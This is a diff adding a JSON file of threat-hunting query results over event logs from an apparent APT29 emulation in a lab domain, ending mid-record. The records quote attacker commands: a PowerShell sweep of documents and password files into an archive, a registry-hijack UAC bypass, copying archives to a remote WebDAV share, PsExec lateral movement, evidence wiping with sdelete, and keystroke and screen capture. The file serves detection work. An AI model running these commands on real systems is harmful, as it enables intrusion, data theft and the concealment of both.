@@ -1,0 +1,917 @@
+{
+ "case": "C2-apt29-day1",
+ "ran": "2026-12-24 16:15 UTC",
+ "queries": {
+  "A1-near": {
+   "sha256": "c04562f174212bd66347ca93bd46f2b3948446b898b22a3f7cfc4e0641d65c78",
+   "rows": [
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 372,
+     "TimeCreated": "2020-05-02T02:55:57.730Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 346422,
+     "Shows": "C:\\Windows\\explorer.exe started as DMEVALS\\pbeesly: \"C:\\ProgramData\\victim\\\u00e2\u20ac\u00aecod.3aka3.scr\" /S"
+    }
+   ]
+  },
+  "A1": {
+   "sha256": "5e24569ada0d4b3ad3c099365510a83db5c00e85f4d6d85ef0425de3390fb241",
+   "rows": []
+  },
+  "A10": {
+   "sha256": "79e351d66d0c1719e869aa8a4958e84f25d6efa546965528a9f47a89570e48be",
+   "rows": [
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 89438,
+     "TimeCreated": "2020-05-02T03:08:52.374Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 11,
+     "EventRecordID": 384318,
+     "Shows": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\powershell.exe wrote C:\\Users\\pbeesly\\AppData\\Roaming\\OfficeSupplies.7z"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 89586,
+     "TimeCreated": "2020-05-02T03:08:52.430Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 3,
+     "EventRecordID": 384417,
+     "Shows": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -> 192.168.0.4:80"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 89616,
+     "TimeCreated": "2020-05-02T03:08:52.443Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 4103,
+     "EventRecordID": 12601,
+     "Shows": "New-PSDrive  -> \\\\192.168.0.4\\webdav"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 89620,
+     "TimeCreated": "2020-05-02T03:08:52.446Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 4103,
+     "EventRecordID": 12603,
+     "Shows": "Copy-Item C:\\Users\\pbeesly\\AppData\\Roaming\\OfficeSupplies.7z -> WebDavShare:\\OfficeSupplies.7z"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 89942,
+     "TimeCreated": "2020-05-02T03:08:52.553Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 11,
+     "EventRecordID": 384662,
+     "Shows": "C:\\windows\\system32\\svchost.exe wrote C:\\Windows\\ServiceProfiles\\LocalService\\AppData\\Local\\Temp\\TfsStore\\Tfs_DAV\\{D41027F8-ED53-41EF-8E3F-1F4E4D876B5A}.7z"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 89943,
+     "TimeCreated": "2020-05-02T03:08:52.553Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 11,
+     "EventRecordID": 384663,
+     "Shows": "C:\\windows\\system32\\svchost.exe wrote C:\\Windows\\ServiceProfiles\\LocalService\\AppData\\Local\\Temp\\TfsStore\\Tfs_DAV\\{D41027F8-ED53-41EF-8E3F-1F4E4D876B5A}.7z"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 92261,
+     "TimeCreated": "2020-05-02T03:10:24.453Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 4103,
+     "EventRecordID": 12668,
+     "Shows": "New-PSDrive  -> \\\\192.168.0.4\\webdav"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 92265,
+     "TimeCreated": "2020-05-02T03:10:24.455Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 4103,
+     "EventRecordID": 12670,
+     "Shows": "Copy-Item WebDavShare:\\python.exe -> \\\\NASHUA\\ADMIN$\\Temp\\python.exe"
+    }
+   ]
+  },
+  "A11": {
+   "sha256": "36dcf9931fb20bc62e64d75f774debfadb3960bef206a117512f6b3b9445ebeb",
+   "rows": [
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 93755,
+     "TimeCreated": "2020-05-02T03:11:19.057Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 385321,
+     "Shows": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe started: \"C:\\Program Files\\SysinternalsSuite\\PsExec64.exe\" -accepteula \\\\NASHUA -u dmevals\\pbeesly -p <password removed> -i 2 C:\\Windows\\Temp\\python.exe"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 94131,
+     "TimeCreated": "2020-05-02T03:11:41.219Z",
+     "Computer": "NASHUA.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 347548,
+     "Shows": "C:\\Windows\\PSEXESVC.exe started: \"C:\\Windows\\Temp\\python.exe\" "
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 94950,
+     "TimeCreated": "2020-05-02T03:12:25.645Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 385444,
+     "Shows": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe started: \"C:\\Program Files\\SysinternalsSuite\\PsExec64.exe\" -accepteula \\\\NASHUA -u dmevals\\pbeesly -p <password removed> -i 2 C:\\Windows\\Temp\\python.exe"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 95332,
+     "TimeCreated": "2020-05-02T03:12:47.869Z",
+     "Computer": "NASHUA.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 347876,
+     "Shows": "C:\\Windows\\PSEXESVC.exe started: \"C:\\Windows\\Temp\\python.exe\" "
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 95904,
+     "TimeCreated": "2020-05-02T03:13:29.132Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 385554,
+     "Shows": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe started: \"C:\\Program Files\\SysinternalsSuite\\PsExec64.exe\" -accepteula \\\\NASHUA -u dmevals\\pbeesly -p <password removed> -i 2 C:\\Windows\\Temp\\python.exe"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 96307,
+     "TimeCreated": "2020-05-02T03:13:50.294Z",
+     "Computer": "NASHUA.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 348170,
+     "Shows": "C:\\Windows\\PSEXESVC.exe started: \"C:\\Windows\\Temp\\python.exe\" "
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 102042,
+     "TimeCreated": "2020-05-02T03:14:43.372Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 387481,
+     "Shows": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe started: \"C:\\Program Files\\SysinternalsSuite\\PsExec64.exe\" -accepteula \\\\NASHUA -u dmevals\\pbeesly -p <password removed> -i 2 C:\\Windows\\Temp\\python.exe"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 102445,
+     "TimeCreated": "2020-05-02T03:15:04.556Z",
+     "Computer": "NASHUA.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 351342,
+     "Shows": "C:\\Windows\\PSEXESVC.exe started: \"C:\\Windows\\Temp\\python.exe\" "
+    }
+   ]
+  },
+  "A12": {
+   "sha256": "92b70e8e1800ef7cc0b1f0cb682ee2fb91adb2e54d286258f87c420e68bcf10a",
+   "rows": [
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 105506,
+     "TimeCreated": "2020-05-02T03:16:19.677Z",
+     "Computer": "NASHUA.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 353030,
+     "Shows": "\"C:\\Windows\\Temp\\Rar.exe\" a -hp<password removed> C:\\Users\\pbeesly\\Desktop\\working.zip C:\\Users\\pbeesly\\AppData\\Roaming\\working.zip"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 105751,
+     "TimeCreated": "2020-05-02T03:16:21.751Z",
+     "Computer": "NASHUA.dmevals.local",
+     "EventID": 11,
+     "EventRecordID": 353215,
+     "Shows": "C:\\Windows\\Temp\\Rar.exe wrote C:\\Users\\pbeesly\\Desktop\\working.zip"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 117721,
+     "TimeCreated": "2020-05-02T03:17:43.537Z",
+     "Computer": "NASHUA.dmevals.local",
+     "EventID": 23,
+     "EventRecordID": 354559,
+     "Shows": "C:\\Windows\\Temp\\sdelete64.exe deleted C:\\Users\\pbeesly\\Desktop\\working.zip"
+    }
+   ]
+  },
+  "A13": {
+   "sha256": "62baf909ee183301ddda5bb2a8d5528e1ede3c844e1d206203dd93b9ef2755ce",
+   "rows": [
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 114682,
+     "TimeCreated": "2020-05-02T03:16:53.506Z",
+     "Computer": "NASHUA.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 353503,
+     "Shows": ".\\sdelete64.exe  /accepteula \"C:\\Windows\\Temp\\Rar.exe\""
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 114776,
+     "TimeCreated": "2020-05-02T03:16:53.542Z",
+     "Computer": "NASHUA.dmevals.local",
+     "EventID": 23,
+     "EventRecordID": 353550,
+     "Shows": "C:\\Windows\\Temp\\sdelete64.exe deleted C:\\Windows\\Temp\\Rar.exe"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 116738,
+     "TimeCreated": "2020-05-02T03:17:19.147Z",
+     "Computer": "NASHUA.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 354433,
+     "Shows": ".\\sdelete64.exe  /accepteula \"C:\\Users\\pbeesly\\AppData\\Roaming\\working.zip\" "
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 116776,
+     "TimeCreated": "2020-05-02T03:17:19.163Z",
+     "Computer": "NASHUA.dmevals.local",
+     "EventID": 23,
+     "EventRecordID": 354471,
+     "Shows": "C:\\Windows\\Temp\\sdelete64.exe deleted C:\\Users\\pbeesly\\ZZZZZZZZZZZZZZZZZZZZZZZ.ZZZ"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 117660,
+     "TimeCreated": "2020-05-02T03:17:41.521Z",
+     "Computer": "NASHUA.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 354515,
+     "Shows": ".\\sdelete64.exe  /accepteula \"C:\\Users\\pbeesly\\Desktop\\working.zip\""
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 117721,
+     "TimeCreated": "2020-05-02T03:17:43.537Z",
+     "Computer": "NASHUA.dmevals.local",
+     "EventID": 23,
+     "EventRecordID": 354559,
+     "Shows": "C:\\Windows\\Temp\\sdelete64.exe deleted C:\\Users\\pbeesly\\Desktop\\working.zip"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 118498,
+     "TimeCreated": "2020-05-02T03:17:53.817Z",
+     "Computer": "NASHUA.dmevals.local",
+     "EventID": 23,
+     "EventRecordID": 355222,
+     "Shows": "C:\\windows\\system32\\cmd.exe deleted C:\\Windows\\Temp\\sdelete64.exe"
+    }
+   ]
+  },
+  "A14": {
+   "sha256": "feb1318ed0c8a71e821a9eda26a1795bf8657b5861dd2e468433d19e6ac86c97",
+   "rows": [
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 132297,
+     "TimeCreated": "2020-05-02T03:19:53.189Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 395652,
+     "Shows": "C:\\Windows\\System32\\services.exe started as NT AUTHORITY\\SYSTEM: C:\\Windows\\System32\\javamtsup.exe"
+    }
+   ]
+  },
+  "A2": {
+   "sha256": "2e2ef62dda9c352544a1644a31a97f2145007b036f235d89e9799100fd3e6549",
+   "rows": [
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 649,
+     "TimeCreated": "2020-05-02T02:56:05.830Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 346562,
+     "Shows": "C:\\ProgramData\\victim\\\u00e2\u20ac\u00aecod.3aka3.scr started: \"C:\\windows\\system32\\cmd.exe\""
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 827,
+     "TimeCreated": "2020-05-02T02:56:15.884Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 346599,
+     "Shows": "C:\\Windows\\System32\\cmd.exe started: powershell"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 3875,
+     "TimeCreated": "2020-05-02T02:57:13.954Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 347972,
+     "Shows": "C:\\ProgramData\\victim\\\u00e2\u20ac\u00aecod.3aka3.scr started: \"C:\\windows\\system32\\cmd.exe\""
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 3964,
+     "TimeCreated": "2020-05-02T02:57:16.993Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 348021,
+     "Shows": "C:\\Windows\\System32\\cmd.exe started: powershell"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 7989,
+     "TimeCreated": "2020-05-02T02:59:05.355Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 349873,
+     "Shows": "C:\\Windows\\System32\\cmd.exe started: powershell"
+    }
+   ]
+  },
+  "A3-near": {
+   "sha256": "65e719cd2642c60ea502adf0d5731736982c0649e983a64dda72369344c1b702",
+   "rows": [
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 1558,
+     "TimeCreated": "2020-05-02T02:56:18.140Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 4104,
+     "EventRecordID": 8328,
+     "Shows": "$env:APPDATA;$files=ChildItem -Path $env:USERPROFILE\\ -Include *.doc,*.xps,*.xls,*.ppt,*.pps,*.wps,*.wpd,*.ods,*.odt,*.lwp,*.jtd,*.pdf,*.zip,*.rar,*.docx,*.url,*.xlsx,*.pptx,*.ppsx,*.pst,*.ost,*psw*,*pass*,*login*,*admin*,*sifr*,*sifer*,*vpn,*.jpg,*.txt,*.lnk -Recurse -ErrorAction SilentlyContinue | Select -ExpandProperty FullName; Compress-Archive -LiteralPath $files -CompressionLevel Optimal -DestinationPath $env:APPDATA\\Draft.Zip -Force"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 1933,
+     "TimeCreated": "2020-05-02T02:56:19.260Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 4103,
+     "EventRecordID": 8394,
+     "Shows": "into C:\\Users\\pbeesly\\AppData\\Roaming\\Draft.Zip: C:\\Users\\pbeesly\\Desktop\\Microsoft Edge.lnk, C:\\Users\\pbeesly\\Favorites\\Bing.url, C:\\Users\\pbeesly\\Links\\Desktop.lnk, C:\\Users\\pbeesly\\Links\\Downloads.lnk"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 2461,
+     "TimeCreated": "2020-05-02T02:56:20.426Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 11,
+     "EventRecordID": 347743,
+     "Shows": "C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe wrote C:\\Users\\pbeesly\\AppData\\Roaming\\Draft.Zip"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 86739,
+     "TimeCreated": "2020-05-02T03:08:45.515Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 4103,
+     "EventRecordID": 12568,
+     "Shows": "into C:\\Users\\pbeesly\\AppData\\Roaming\\OfficeSupplies.7z: C:\\Users\\pbeesly\\Downloads\\"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 104852,
+     "TimeCreated": "2020-05-02T03:16:01.395Z",
+     "Computer": "NASHUA.dmevals.local",
+     "EventID": 4103,
+     "EventRecordID": 1782,
+     "Shows": "into C:\\Users\\pbeesly\\AppData\\Roaming\\working.zip: C:\\Users\\pbeesly\\Desktop\\Microsoft Edge.lnk, C:\\Users\\pbeesly\\Favorites\\Bing.url, C:\\Users\\pbeesly\\Links\\Desktop.lnk, C:\\Users\\pbeesly\\Links\\Downloads.lnk"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 105262,
+     "TimeCreated": "2020-05-02T03:16:02.537Z",
+     "Computer": "NASHUA.dmevals.local",
+     "EventID": 11,
+     "EventRecordID": 352962,
+     "Shows": "C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe wrote C:\\Users\\pbeesly\\AppData\\Roaming\\working.zip"
+    }
+   ]
+  },
+  "A3": {
+   "sha256": "b29ae66c657caf55d5bb341bd4a735e9be11cdffa99c34c3425cfca31b17d2c7",
+   "rows": []
+  },
+  "A4": {
+   "sha256": "eb516ac22f35889d8e014d0256fa9e624aed3e217662a9be9cca8b40c28972d3",
+   "rows": [
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 5628,
+     "TimeCreated": "2020-05-02T02:58:20.597Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 13,
+     "EventRecordID": 348643,
+     "Shows": "HKU\\S-1-5-21-1830255721-3727074217-2423397540-1107_Classes\\Folder\\shell\\open\\command\\(Default) = powershell.exe -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g="
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 5744,
+     "TimeCreated": "2020-05-02T02:58:32.662Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 13,
+     "EventRecordID": 348647,
+     "Shows": "HKU\\S-1-5-21-1830255721-3727074217-2423397540-1107_Classes\\Folder\\shell\\open\\command\\DelegateExecute = (Empty)"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 6001,
+     "TimeCreated": "2020-05-02T02:58:43.757Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 348657,
+     "Shows": "C:\\Windows\\System32\\cmd.exe started with Medium integrity: C:\\windows\\system32\\sdclt.exe"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 6066,
+     "TimeCreated": "2020-05-02T02:58:43.780Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 348722,
+     "Shows": "C:\\Windows\\System32\\cmd.exe started with Medium integrity: \"C:\\windows\\system32\\sdclt.exe\" "
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 6639,
+     "TimeCreated": "2020-05-02T02:58:45.945Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 348988,
+     "Shows": "C:\\Windows\\System32\\cmd.exe started with High integrity: \"C:\\windows\\system32\\sdclt.exe\" "
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 6746,
+     "TimeCreated": "2020-05-02T02:58:45.981Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 349079,
+     "Shows": "C:\\Windows\\System32\\sdclt.exe started with High integrity: \"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 6929,
+     "TimeCreated": "2020-05-02T02:58:46.047Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 349211,
+     "Shows": "C:\\Windows\\System32\\control.exe started with High integrity: \"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $"
+    }
+   ]
+  },
+  "A5": {
+   "sha256": "03651ace146c4f7150304619e68fc84c72db8d50f5f2f6e2fa0db156dfc86878",
+   "rows": [
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 9013,
+     "TimeCreated": "2020-05-02T02:59:16.725Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 4104,
+     "EventRecordID": 8471,
+     "Shows": "Remove-Item -Path HKCU:\\Software\\Classes\\Folder* -Recurse -Force"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 9160,
+     "TimeCreated": "2020-05-02T02:59:16.772Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 12,
+     "EventRecordID": 350757,
+     "Shows": "DeleteKey HKU\\S-1-5-21-1830255721-3727074217-2423397540-1107_Classes\\Folder\\shell\\open\\command"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 9161,
+     "TimeCreated": "2020-05-02T02:59:16.773Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 12,
+     "EventRecordID": 350758,
+     "Shows": "DeleteKey HKU\\S-1-5-21-1830255721-3727074217-2423397540-1107_Classes\\Folder\\shell\\open"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 9162,
+     "TimeCreated": "2020-05-02T02:59:16.774Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 12,
+     "EventRecordID": 350759,
+     "Shows": "DeleteKey HKU\\S-1-5-21-1830255721-3727074217-2423397540-1107_Classes\\Folder\\shell"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 9163,
+     "TimeCreated": "2020-05-02T02:59:16.774Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 12,
+     "EventRecordID": 350760,
+     "Shows": "DeleteKey HKU\\S-1-5-21-1830255721-3727074217-2423397540-1107_Classes\\Folder"
+    }
+   ]
+  },
+  "A6-near": {
+   "sha256": "29dab5a1e92cb1fd30720e1720dbe9ae62da008bb37a8bd29f85069f7795858e",
+   "rows": [
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 45304,
+     "TimeCreated": "2020-05-02T03:02:06.094Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 361496,
+     "Shows": "\"C:\\Program Files\\SysinternalsSuite\\sdelete64.exe\" /accepteula C:\\programdata\\victim\\???cod.3aka3.scr"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 48960,
+     "TimeCreated": "2020-05-02T03:03:16.071Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 362808,
+     "Shows": "\"C:\\Program Files\\SysinternalsSuite\\sdelete64.exe\" /accepteula C:\\Users\\pbeesly\\AppData\\Roaming\\Draft.Zip"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 49020,
+     "TimeCreated": "2020-05-02T03:03:16.092Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 23,
+     "EventRecordID": 362852,
+     "Shows": "deleted C:\\Users\\pbeesly\\ZZZZZZZZZZZZZZZZZZZZZ.ZZZ"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 49857,
+     "TimeCreated": "2020-05-02T03:03:35.383Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 362921,
+     "Shows": "\"C:\\Program Files\\SysinternalsSuite\\sdelete64.exe\" /accepteula C:\\Users\\pbeesly\\Downloads\\SysinternalsSuite.zip"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 50013,
+     "TimeCreated": "2020-05-02T03:03:39.433Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 23,
+     "EventRecordID": 362968,
+     "Shows": "deleted C:\\Users\\pbeesZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZ.ZZZ"
+    }
+   ]
+  },
+  "A6": {
+   "sha256": "822bd72e365ae5d7fc6d9dccaea156fb6fb6ca6c9c39222c6b5553f40fc0343a",
+   "rows": []
+  },
+  "A7": {
+   "sha256": "f3579f168de1f2a0f83c049edab458d80c8382e098bb1cdb647e5dd1592f8e2b",
+   "rows": [
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 50932,
+     "TimeCreated": "2020-05-02T03:04:16.783Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 4697,
+     "EventRecordID": 73622,
+     "Shows": "service javamtsup -> C:\\Windows\\System32\\javamtsup.exe"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 50936,
+     "TimeCreated": "2020-05-02T03:04:16.785Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 7045,
+     "EventRecordID": 549,
+     "Shows": "service Java(TM) Virtual Machine Support Service -> C:\\Windows\\System32\\javamtsup.exe"
+    }
+   ]
+  },
+  "A8": {
+   "sha256": "c03bb2194d410509013748d82a5b5add7a568564245871df3818abc139de57c4",
+   "rows": [
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 51064,
+     "TimeCreated": "2020-05-02T03:04:24.839Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 11,
+     "EventRecordID": 363197,
+     "Shows": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\powershell.exe wrote C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp\\hostui.lnk"
+    }
+   ]
+  },
+  "A9-near": {
+   "sha256": "9dad9bdcbdfd811a165083b79560e2d0d1255bc946deb04c71353c63fb777050",
+   "rows": [
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 52208,
+     "TimeCreated": "2020-05-02T03:04:36.294Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 1,
+     "EventRecordID": 364220,
+     "Shows": "\"C:\\Program Files\\SysinternalsSuite\\accesschk.exe\" (company: -, product: -)"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 52212,
+     "TimeCreated": "2020-05-02T03:04:36.295Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 7,
+     "EventRecordID": 364224,
+     "Shows": "loaded C:\\Program Files\\SysinternalsSuite\\accessChk.exe, signed: false"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 52223,
+     "TimeCreated": "2020-05-02T03:04:37.287Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 11,
+     "EventRecordID": 364235,
+     "Shows": "C:\\Program Files\\SysinternalsSuite\\accesschk.exe wrote C:\\Program Files\\SysinternalsSuite\\passwordsDB"
+    }
+   ]
+  },
+  "A9": {
+   "sha256": "167fdb93c5c406de2ab2f7f6fe24a9d7d629c353fdce494f2520227f51994731",
+   "rows": []
+  },
+  "also": {
+   "sha256": "f3d47658e7cac5ff92061863f2057da928e2a6d20127f97249dc574bcb494cab",
+   "rows": [
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 53006,
+     "TimeCreated": "2020-05-02T03:04:58.548Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 11,
+     "EventRecordID": 364565,
+     "Shows": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\powershell.exe wrote C:\\Users\\pbeesly\\Downloads\\coyn5igj.3io.pfx"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 57899,
+     "TimeCreated": "2020-05-02T03:05:55.338Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 4104,
+     "EventRecordID": 10619,
+     "Shows": "Invoke-ScreenCapture;Start-Sleep -Seconds 3;View-Job -JobName \"Screenshot\""
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 58875,
+     "TimeCreated": "2020-05-02T03:06:01.662Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 11,
+     "EventRecordID": 367516,
+     "Shows": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe wrote C:\\Users\\pbeesly\\Downloads\\gwq4xdwv.s5g.bmp"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 61162,
+     "TimeCreated": "2020-05-02T03:06:43.474Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 4103,
+     "EventRecordID": 10654,
+     "Shows": "Get-Clipboard ran"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 61576,
+     "TimeCreated": "2020-05-02T03:06:59.619Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 4104,
+     "EventRecordID": 10667,
+     "Shows": "Get-Keystrokes;Start-Sleep -Seconds 15;View-Job -JobName \"Keystrokes\""
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 89957,
+     "TimeCreated": "2020-05-02T03:08:52.557Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 23,
+     "EventRecordID": 384677,
+     "Shows": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\powershell.exe deleted C:\\Users\\pbeesly\\Downloads\\coyn5igj.3io.pfx"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 89958,
+     "TimeCreated": "2020-05-02T03:08:53.548Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 23,
+     "EventRecordID": 384678,
+     "Shows": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\powershell.exe deleted C:\\Users\\pbeesly\\Downloads\\gwq4xdwv.s5g.bmp"
+    },
+    {
+     "FileId": "98a073140860560d",
+     "EventIndex": 89960,
+     "TimeCreated": "2020-05-02T03:08:53.548Z",
+     "Computer": "SCRANTON.dmevals.local",
+     "EventID": 23,
+     "EventRecordID": 384680,
